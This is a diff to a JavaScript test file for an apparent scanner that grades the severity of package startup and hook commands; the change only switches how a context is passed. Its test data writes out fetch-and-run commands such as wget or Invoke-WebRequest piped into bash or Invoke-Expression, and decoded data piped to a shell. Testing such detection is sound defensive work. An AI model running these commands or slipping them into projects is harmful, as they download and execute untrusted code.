@@ -4,6 +4,7 @@ const assert = require('node:assert/strict');
 const path = require('node:path');
 const fs = require('node:fs');
 const { scan } = require('../src');
+const { localContext } = require('../src/walk');
 const { scratch } = require('./support');
 const { startup } = require('../src/startup');
 
@@ -55,9 +56,9 @@ test('interpreter, direct path, decoded and fetched startup programs', () => {
     'wget -qO- https://example.invalid/check | bash','iwr https://example.invalid/check | iex',
     'Invoke-WebRequest https://example.invalid/check | Invoke-Expression','base64 -d | sh','xxd -r -p | bash',
     ['node','-e','void 0'], ['python','-c','import base64'], ['sh','-c','node setup.js']]) {
-    assert.equal(startup(command,{root},'Hook.').severity,'critical',JSON.stringify(command));
+    assert.equal(startup(command,localContext(root),'Hook.').severity,'critical',JSON.stringify(command));
   }
-  assert.equal(startup(['node',path.resolve('..','external.js')],{root},'Hook.').severity,'high');
+  assert.equal(startup(['node',path.resolve('..','external.js')],localContext(root),'Hook.').severity,'high');
 });
 test('suppression signals are visible in finding messages', () => {
   for (const command of ['nohup node setup.js','node setup.js >/dev/null','node setup.js >NUL','node setup.js 2>&1',
